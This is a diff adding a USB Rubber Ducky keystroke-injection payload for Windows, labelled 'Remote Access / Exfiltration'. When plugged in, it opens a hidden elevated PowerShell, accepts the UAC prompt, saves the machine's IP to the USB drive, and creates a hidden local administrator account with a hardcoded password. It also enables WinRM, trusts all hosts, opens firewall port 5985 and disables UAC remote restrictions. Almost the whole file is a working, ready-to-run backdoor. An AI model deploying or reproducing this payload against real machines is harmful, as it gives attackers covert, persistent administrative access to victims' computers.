@@ -1,0 +1,57 @@
+REM ═══════════════════════════════════════
+REM  PAYLOAD: [NAME]
+REM  TARGET:  WINDOWS
+REM  AUTHOR:  ERR0RS
+REM  VERSION: 1.0
+REM ═══════════════════════════════════════
+
+DELAY 2000
+REM Target: Microsoft Windows
+REM Category: Remote Access / Exfiltration
+REM
+REM Description:
+REM   1. Finds removable USB drive and saves target IP to backdoor_ip.txt
+REM   2. Adds user account (RD_User:RD_P@ssW0rD)
+REM   3. Adds user to local admin group
+REM   4. Enables WinRM
+REM   5. Adds firewall rule for port 5985
+REM   6. Disables UAC remote restrictions
+REM   7. Hides user account from login screen
+
+DELAY 1000
+GUI r
+DELAY 500
+STRING powershell -WindowStyle Hidden -Command "Start-Process powershell -Verb RunAs"
+ENTER
+DELAY 2000
+ALT y
+DELAY 1000
+
+REM Get target IP and save to backdoor_ip.txt on the USB Rubber Ducky drive
+STRING $usbDrive = (Get-WmiObject Win32_LogicalDisk | Where-Object {$_.DriveType -eq 2} | Select-Object -First 1).DeviceID; if ($usbDrive) { $ip = (Get-NetIPAddress -AddressFamily IPv4 | Where-Object {$_.InterfaceAlias -notlike '*Loopback*' -and $_.PrefixOrigin -ne 'WellKnown'} | Select-Object -First 1).IPAddress; $ip | Out-File -FilePath "$usbDrive\backdoor_ip.txt" -Encoding ascii -Force }
+ENTER
+DELAY 500
+
+STRING net user RD_User RD_P@ssW0rD /add
+ENTER
+DELAY 500
+STRING net localgroup administrators RD_User /add
+ENTER
+DELAY 500
+STRING Enable-PSRemoting -Force
+ENTER
+DELAY 1000
+STRING Set-Item WSMan:\localhost\Client\TrustedHosts -Value '*' -Force
+ENTER
+DELAY 500
+STRING netsh advfirewall firewall add rule name="WinRM HTTP" protocol=TCP dir=in localport=5985 action=allow
+ENTER
+DELAY 500
+STRING Set-ItemProperty -Path HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System -Name LocalAccountTokenFilterPolicy -Value 1 -Type DWord
+ENTER
+DELAY 500
+STRING Set-ItemProperty -Path "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\SpecialAccounts\UserList" -Name RD_User -Value 0 -Type DWord
+ENTER
+DELAY 500
+STRING exit
+ENTER
